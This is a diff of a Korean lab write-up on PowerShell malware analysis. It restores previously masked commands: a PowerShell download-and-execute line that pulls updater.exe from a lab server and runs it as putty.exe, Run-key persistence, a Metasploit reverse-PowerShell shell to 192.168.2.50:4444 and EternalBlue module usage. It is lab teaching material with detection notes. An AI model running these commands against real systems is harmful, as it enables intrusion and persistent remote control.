@@ -42,47 +42,93 @@ notion_source: "https://app.notion.com/p/powershell-438aa16a5aa4801b8c18cb408041
 
 ## 1.1 PowerShell 다운로드 및 실행 흔적 분석
 
-원문에서는 PowerShell-1.bat이 실습 서버에서 실행 파일을 요청하고 `C:\\putty.exe`라는 이름으로 저장한 뒤 실행하는 흐름을 기록했다. 공개본에서는 다운로드 및 실행을 직접 수행하는 명령은 마스킹하고, HTTP 요청·파일 생성·프로세스 생성이라는 분석 관찰점과 원본 화면을 보존한다.
+PowerShell-1.bat 파일에 작성된 파워셀 악성코드를 분석한다.
+<img width="837" height="484" alt="image" src="https://github.com/user-attachments/assets/54a6de69-a1bc-4bd5-9f3e-28d5c83820bb" />
 
-SysAnalyzer의 debug.log와 dirwatch.log는 다운로드된 파일의 실행 시도와 파일 시스템 변경을 확인하는 근거다. 파일명만으로 정체를 단정하지 않고 SHA-256, 서명, PE 메타데이터를 함께 확인해야 한다.
+PowerShell-1.bat
+```
+PowerShell (New-Object 
+System.Net.WebClient).DonwloadFile("http://192.168.2.182/updater.exe", "c:/putty.exe");(New-Object -com Shell.Application).ShellExecute("c:/putty.exe");
+```
+192.168.2.182로부터 updater.exe 파일을 다운로드하여 C 드라이브에 putty.exe 이름으로 저장한다. 그리고 putty.exe를 실행한다.
+
+2. procexp를 실행하고 Powrshell.bat을 실행항 후 프로세스 동작 관련 내용을 확인한다.
+   <img width="706" height="61" alt="image" src="https://github.com/user-attachments/assets/f7b9670c-6f14-4479-b481-8f1e7e40734f" />
+   <img width="248" height="146" alt="image" src="https://github.com/user-attachments/assets/39465096-be59-4487-a274-0bc75ff5293f" />
+
+3. C 드라이브에 다룬된 putty.exe를 확인하고 삭제한다.
+
+## 1.3 wirehshark를 통한 원격서버 접속
+<img width="1001" height="309" alt="image" src="https://github.com/user-attachments/assets/761e405b-6eeb-426b-9337-2cb962a4854b" />
+
+TCP 연결을 실행하고 GET 메서드를 통해 updater.exe 파일을 요청하고 다운로드 하였다.
+
+SysAnalyzer의 debug.log를 확인하여 다운로드한 putty.exe를 실행한것을 확인한다.
+
+<img width="887" height="301" alt="image" src="https://github.com/user-attachments/assets/27a08478-b263-4c93-bc31-822a89f7f81a" />
+
+C 드라이브에 다운로드한 putty.exe 파일을 다운로드하였기 때문에 dirwatch.log에도 기록된다.
+<img width="1031" height="340" alt="image" src="https://github.com/user-attachments/assets/4044deb1-0e25-41b0-99fa-f12d91e961e3" />
+
+
 
 ## 2. Regshot을 이용한 변경 사항 비교
 
-먼저 Regshot 1.9.0을 실행해 시스템 변경 전후를 비교할 준비를 했다. 비교 결과 화면에는 두 개의 레지스트리 키가 추가된 것으로 표시된다.
+1. PowerShell-2.bat 파일에 작성된 파워셀 악성코드를 분석한다.
+PowerShell-2.bat
+<img width="1247" height="267" alt="image" src="https://github.com/user-attachments/assets/ac90e22a-c341-4212-9b44-620f27eb5c56" />
 
+reg add 윈도우 명령을 통해 C 드라이브에 putty.exe를 실행하는 레지스트리 키 값을 생성한다.
+
+2.RegShot을 통해 레지스트리 1차 스냅샷을 찍는다
 ![분석 이미지 1](/assets/images/powershell-reverse-shell/001.png)
+
+3.PowerShell-2.bat 파일을 실행한다
+4.Regshot을 통해 레지스트리 2차 스냅샷을 실행하고 비교한다.
 
 ![분석 이미지 2](/assets/images/powershell-reverse-shell/002.png)
 
-결과에 표시된 경로는 `HKLM\\SYSTEM\\ControlSet001\\Enum\\Root\\LEGACY_PROCEXP152\\0000\\Control` 및 `HKLM\\SYSTEM\\CurrentControlSet\\Enum\\Root\\LEGACY_PROCEXP152\\0000\\Control`이다.
+5.윈도우 레지스트리에 MalService 키값이 생성되었는지 확인한다. 
+<img width="1243" height="431" alt="image" src="https://github.com/user-attachments/assets/c41be153-9c0f-4b40-a0d3-04f74c83896b" />
 
-이름에 `PROCEXP152`가 포함되어 있으므로 Process Explorer의 드라이버/장치 등록 과정에서 생성된 항목일 가능성을 고려해야 한다. 따라서 이 두 키를 곧바로 이번 페이로드의 지속성 흔적으로 분류해서는 안 된다. 비교 전후에 Process Explorer를 실행했는지, 드라이버가 로드됐는지 함께 확인해야 한다.
+`HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run`
 
-## 2.1 Run 키 등록 행위
+값의 데이터는 `cmd /c PowerShell ... ShellExecute('c:\\putty.exe')` 형태로 표시된다. 즉, Windows 로그인 시 Run 키가 명령을 실행하고, PowerShell과 COM 기반 ShellExecute를 거쳐 `C:\\putty.exe`를 시작하도록 구성한 흔적이다.
 
-원문 PowerShell-2.bat 실습은 Windows Run 경로에 `Malservice` 값을 등록해 로그온 시 실행되도록 구성한 사례다. 레지스트리 변경 명령과 값 데이터 중 실행 가능한 부분은 공개본에서 마스킹하고, 키 경로·값 이름·로그온 자동 실행이라는 분석 맥락을 유지한다.
+레지스트리 편집기 화면에서는 다음 위치의 Malservice 값이 확인된다.
+<img width="851" height="185" alt="image" src="https://github.com/user-attachments/assets/0ab5a5f2-7d87-40f1-b665-4bb6ac28c026" />
+Run 키는 Windows 로그인 시 등록된 프로그램을 자동 실행하는 위치이며, 여기에 등록되면 윈도우에서 로그온을 할때마다 서비스가 올라탈 수 있다.
+
+이 동작은 MITRE ATT&CK의 T1547.001 - Registry Run Keys / Startup Folder에 해당하는 지속성 기법과 연결된다.
+
+
+## 재부팅 이후 지속성 확인
+
+Windows 재시작 화면을 통해 재부팅 과정을 확인했다.
+<img width="949" height="586" alt="image" src="https://github.com/user-attachments/assets/9adb7eb3-0400-4503-840a-ec0f2f7d8d2e" />
+재시작 이후 Process Explorer 화면에서도 putty.exe 파일이 실행된다. 로그인 이후 자동 실행이 된것을 확인할 수 있다.
+<img width="248" height="146" alt="image" src="https://github.com/user-attachments/assets/c76d3bd1-029a-4ed5-a885-5ae39d4d3a05" />
+
 
 ## 3. PowerShell 역방향 셸 준비
 
-Kali 화면에서는 `cmd/windows/reverse_powershell` 유형의 페이로드를 준비하고, 콜백 주소를 `192.168.2.50`, 포트를 `4444`로 설정한 흔적이 보인다. 생성 결과는 `PowerShell-3.bat` 파일로 저장되며 화면에 표시된 페이로드 크기는 1,225 bytes다.
+1. Kali 에서 PowerShell-3.bat 파워쉘 악성코드 파일을 제작하고 WIndow7에 복사한다.
+2. `cmd/windows/reverse_powershell` 유형의 페이로드를 준비하고, 콜백 주소를 `192.168.2.50`, 포트를 `4444`로 설정한다 .
 
-![분석 이미지 3](/assets/images/powershell-reverse-shell/003-redacted.svg)
+<img width="749" height="522" alt="image" src="https://github.com/user-attachments/assets/dd4284e0-f4fb-484f-b193-e8603d8f9128" />
 
-Metasploit 콘솔에서는 `multi/handler`를 사용하고 동일한 페이로드 유형과 리스너 주소·포트를 설정한 상태에서 역방향 TCP 연결을 기다린다.
 
-![분석 이미지 4](/assets/images/powershell-reverse-shell/004-redacted.svg)
+3.이후 콘솔에서는 multi/handler를 사용하고 동일한 페이로드 유형과 리스너 주소·포트를 설정한 상태에서 역방향 TCP 연결을 기다린다.
 
-Windows 대상 폴더에는 `PowerShell-1.bat`부터 `PowerShell-7.bat`까지 여러 배치 파일이 보인다. 이 화면은 대상 측에 관련 파일이 존재한다는 점을 보여주지만, 파일 목록만으로 각 파일의 실행 여부까지 확인할 수 있는 것은 아니다.
+<img width="723" height="514" alt="image" src="https://github.com/user-attachments/assets/0773297a-44ab-448f-83de-52f775e3cd3f" />
 
-![분석 이미지 5](/assets/images/powershell-reverse-shell/005.png)
 
-## 4. 역방향 TCP 연결과 PowerShell 동작
+4. Window7에서 PowerShell-3.bat 파일을 실행한다.
+5. kali에서 WIndow7이 Reverset TCP로 연결되었는지 확인한다.
+<img width="635" height="520" alt="image" src="https://github.com/user-attachments/assets/f30baa6b-bb6b-4253-ba55-ebcdc958dcd8" />
 
-![분석 이미지 15](/assets/images/powershell-reverse-shell/006.png)
-
-Metasploit에서 확인한 reverse TCP 세션
-
-핸들러 화면에는 대상 `192.168.2.181`에서 Kali `192.168.2.50:4444`로 연결된 세션이 열렸다고 표시된다. 이어서 Windows 명령 프롬프트의 배너와 프롬프트가 나타나므로, 대상에서 명령 셸을 사용할 수 있는 세션이 성립한 것을 확인할 수 있다.
+6. Notepat++을 이용하여 PowerShell-3.bat 파일에 작성된 파워셀 코드를 확인한다.
+   <img width="1092" height="669" alt="image" src="https://github.com/user-attachments/assets/ad240d8f-cc98-4b15-bcba-ab3b021e9266" />
 
 화면에 기록된 PowerShell 스크립트의 핵심 동작은 다음과 같다.
 
@@ -94,65 +140,58 @@ Metasploit에서 확인한 reverse TCP 세션
 
 즉, PowerShell 자체가 모든 명령을 처리하는 구조라기보다 PowerShell이 TCP 통신과 입출력 중계를 담당하고, 실제 명령 처리는 자식 `cmd.exe`가 수행하는 구조다.
 
-![분석 이미지 6](/assets/images/powershell-reverse-shell/007-redacted.svg)
+이 흐름은 MITRE ATT&CK의 PowerShell 실행 기법인 T1059.001 - PowerShell과 관련된다.
 
-이 흐름은 MITRE ATT&CK의 PowerShell 실행 기법인 [T1059.001 - PowerShell](https://attack.mitre.org/techniques/T1059/001/)과 관련된다.
 
-## 5. 별도 실습: MS17-010(EternalBlue)
 
-다음 두 화면은 앞의 PowerShell 역방향 셸과 구분해야 하는 별도의 실습이다. Metasploit 콘솔에서 Windows SMB의 MS17-010 관련 모듈을 선택한 흔적과 대상 `192.168.2.181`의 SMB 서비스에 대한 테스트 결과가 나타난다.
 
-대상 OS 식별 결과는 Windows 7 Ultimate, 빌드 7601, Service Pack 1로 표시된다. 원문 화면에는 MS17-010 관련 점검·공격 도구의 실행 결과와 추가 명령 셸 세션이 기록되어 있다. 공개본에서는 취약점 악용 모듈의 실행 구문, 옵션, 페이로드 설정 등 재현 가능한 절차는 마스킹하고, 별도 실습이었다는 사실과 관찰된 결과만 남긴다.
 
-![분석 이미지 7](/assets/images/powershell-reverse-shell/008-redacted.svg)
+## 4. 별도 실습: MS17-010(EternalBlue)
 
-![분석 이미지 8](/assets/images/powershell-reverse-shell/009-redacted.svg)
+이터널블루(EternalBlue)는 Windows의 SMBv1(서버 메시지 블록 버전 1) 프로토콜 결함(대표적으로 CVE-2017-0144, MS17-010 계열 CVE-2017-0143~0148)을 노려 원격 코드 실행을 유발하는 익스플로잇 도구로, 이터널블루 요약 페이지에서 개요와 영향 범위를 확인할 수 있다. 미국 국가안보국(NSA)이 개발한 것으로 알려져 있으며, 2017년 4월 해커 그룹 Shadow Brokers가 유출·공개한 뒤 같은 해 5월 워너크라이(WannaCry) 랜섬웨어 확산의 핵심 통로로 쓰였다.
 
-이 세션은 앞 절의 PowerShell 역방향 TCP 세션과 다른 세션이다. 두 결과를 하나의 페이로드 실행 과정으로 합쳐 해석하지 않는다.
+다음 두 화면은 앞의 PowerShell 역방향 셸과 구분해야 하는 별도의 실습이다. Metasploit 콘솔에서 Windows SMB의 MS17-010 관련 모듈을 선택하고 대상 `192.168.2.181`  에게 exploit을 실행한다.
 
-## 6. 프로세스 트리와 파일 흔적
+대상 OS는 Windows 7 이고, smb protocl 취약점을 가지고 있는 os이다.
 
-Process Explorer 화면에서는 `spoolsv.exe`, `cmd.exe`, `powershell.exe`, `putty.exe`가 계층적으로 표시된다. 화면의 트리 구조는 서비스 프로세스 아래에서 명령 셸과 PowerShell이 이어지고, 그 하위에 `putty.exe`가 나타나는 실행 관계를 관찰하는 자료다.
+1. Kali에서 WIndow7으로 MS17-010 EternelBlue 취약점을 이용한 Reverset TCP 공격을 실행하여 악성파일을 유입시키고 실행한다.
 
-![분석 이미지 9](/assets/images/powershell-reverse-shell/010.png)
+```
+msfconsole -q
+msf> use exploit/windows/smb/ms17_010_eternerblue
+```
+<img width="724" height="385" alt="image" src="https://github.com/user-attachments/assets/7cc2b398-fc26-4c0b-8d7e-22eb3e2b0f18" />
 
-Windows 탐색기 화면에서는 `C:\\putty.exe` 파일이 확인된다. 화면에 표시된 크기는 약 8KB다. 파일명만으로 실제 PuTTY 정품인지, 이름만 바꾼 다른 실행 파일인지 판단할 수 없으므로 해시와 디지털 서명, 내부 PE 정보를 별도로 확인해야 한다.
+<img width="1476" height="728" alt="image" src="https://github.com/user-attachments/assets/033f4bdc-74ed-4bac-92e2-6639b9608f73" />
 
-![분석 이미지 10](/assets/images/powershell-reverse-shell/011.png)
+2. Reverset TCP 연결이 완료되었으면 다운로더로 동작하는 파워쉘 스크립트를 실행한다.
 
-## 7. 레지스트리 Run 키를 이용한 자동 실행
+<img width="1077" height="361" alt="image" src="https://github.com/user-attachments/assets/1d057635-50df-45ee-83b6-ab691c3d0dff" />
 
-레지스트리 편집기 화면에서는 다음 위치의 `Malservice` 값이 확인된다.
+3. Window7에서 Porcexp를 실행하여 putty.exe가 동작하고 있는지 확인한다
+   <img width="1028" height="92" alt="image" src="https://github.com/user-attachments/assets/410b6b9f-020e-46aa-ba22-34e110b68d09" />
 
-`HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run`
+4. kali에서 reg add 윈도우 명령어를 통해 윈도우 레지스트리에 파워쉘 스크립트를 등록한다
 
-값의 데이터는 `cmd /c PowerShell ... ShellExecute('c:\\putty.exe')` 형태로 표시된다. 즉, Windows 로그인 시 Run 키가 명령을 실행하고, PowerShell과 COM 기반 ShellExecute를 거쳐 `C:\\putty.exe`를 시작하도록 구성한 흔적이다.
+   <img width="1077" height="501" alt="image" src="https://github.com/user-attachments/assets/fcee5df2-aa83-40ad-a2d8-c8ad29b38286" />
 
-![분석 이미지 11](/assets/images/powershell-reverse-shell/012-redacted.svg)
 
-![분석 이미지 12](/assets/images/powershell-reverse-shell/013-redacted.svg)
+5. Window7에서 윈도우 레지스트리에 Malservice 키값이 생성되었는지 확인한다.
 
-Run 키는 Windows 로그인 시 등록된 프로그램을 자동 실행하는 위치다. 따라서 이 방식은 부팅 초기 단계에서 실행되는 서비스 등록과는 구분해야 한다. HKLM 경로를 수정하려면 관리자 권한이 필요하다.
+   HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\currentVersion\Run\Malservice
 
-이 동작은 MITRE ATT&CK의 [T1547.001 - Registry Run Keys / Startup Folder](https://attack.mitre.org/techniques/T1547/001/)에 해당하는 지속성 기법과 연결된다.
+<img width="1243" height="431" alt="image" src="https://github.com/user-attachments/assets/8f203118-f339-4454-b04c-88085c41f54a" />
 
-## 8. 재부팅 이후 지속성 확인
+6. 재부팅 후 putty.exe가 실행되는지 확인한다.
 
-Windows 재시작 화면을 통해 재부팅 과정을 확인했다.
+   <img width="248" height="146" alt="image" src="https://github.com/user-attachments/assets/e500d89b-9d95-4292-b2ab-f76d24c0843b" />
 
-![분석 이미지 13](/assets/images/powershell-reverse-shell/014.png)
 
-재시작 이후 Process Explorer 화면에서도 `putty.exe` 프로세스가 확인된다. 앞서 확인한 Run 키와 파일 경로를 함께 고려하면 로그인 이후 자동 실행이 발생했을 가능성을 뒷받침한다.
 
-다만 프로세스가 존재한다는 사실만으로 Run 키가 해당 프로세스를 실행한 직접 원인이라고 완전히 증명되는 것은 아니다. 확정하려면 프로세스 시작 시각, 명령줄, 부모 PID, 레지스트리 값의 실행 데이터, 파일 생성 시각을 함께 대조해야 한다. 화면의 트리에서는 `explorer.exe` 아래에 `putty.exe`가 표시되는 것으로 보인다.
 
-![분석 이미지 14](/assets/images/powershell-reverse-shell/015.png)
 
-## 9. SMB 취약점 및 영향 범위
 
-MS17-010은 Windows SMBv1 구현의 취약점 묶음으로, 패치되지 않은 시스템에서 원격 코드 실행 위험을 초래할 수 있다. EternalBlue 실습은 PowerShell 역방향 셸과 별개의 공격 경로로 구분한다. 방어 측에서는 SMBv1 비활성화, MS17-010 보안 업데이트 적용, 외부 SMB 접근 제한, 네트워크 탐지 로그 검토를 우선한다.
-
-## 10. 보안 관점의 분석과 탐지 포인트
+## 5. 보안 관점의 분석과 탐지 포인트
 
 이번 화면에서 확인되는 주요 흔적은 다음과 같다.
 
@@ -175,22 +214,4 @@ MS17-010은 Windows SMBv1 구현의 취약점 묶음으로, 패치되지 않은 
 
 특히 Regshot 결과의 `LEGACY_PROCEXP152` 항목은 Process Explorer 관련 드라이버 흔적일 가능성이 있으므로, 악성 페이로드가 만든 Run 키와 별도로 분류해야 한다.
 
-## 11. 분석 소견
 
-이번 실습에서는 PowerShell 프로세스의 TCP 연결과 명령 셸 연계, Run 키를 통한 자동 실행 흔적을 확인했다. 다만 화면만으로 모든 동작의 인과관계를 단정하기는 어렵기 때문에 프로세스 트리와 명령줄, 레지스트리 변경 시각, 네트워크 로그를 함께 대조할 필요가 있다. MS17-010은 별도 실습 결과로 구분했다.
-
-## 부록. 원문 실행 구문 마스킹 내역
-
-아래는 원문에서 실행 가능한 명령과 스크립트의 존재 및 마스킹 범위를 기록한 것이다. 주변 설명, 분석 절차의 의미, 관찰 결과는 유지한다.
-
-<toggle heading="h2">
-레지스트리 Run 값 등록 기록
-</toggle>
-
-[Run 키에 악성 실행 파일을 자동 실행하도록 등록하는 명령의 실행 부분을 마스킹했다. 레지스트리 경로, 값 이름 Malservice, 로그인 시 자동 실행되는 지속성의 의미와 관찰 결과는 본문에 보존했다.]
-
-<toggle heading="h2">
-기존 PowerShell 스크립트 원문
-</toggle>
-
-[대상에서 리스너로 연결하고 cmd.exe의 표준 입출력을 TCP 스트림에 연결하는 실행 스크립트 본문은 마스킹했다. 연결 방향, 자식 프로세스 생성, 표준 입출력 리디렉션 및 스트림 중계라는 행위 분석은 본문에 보존했다.]
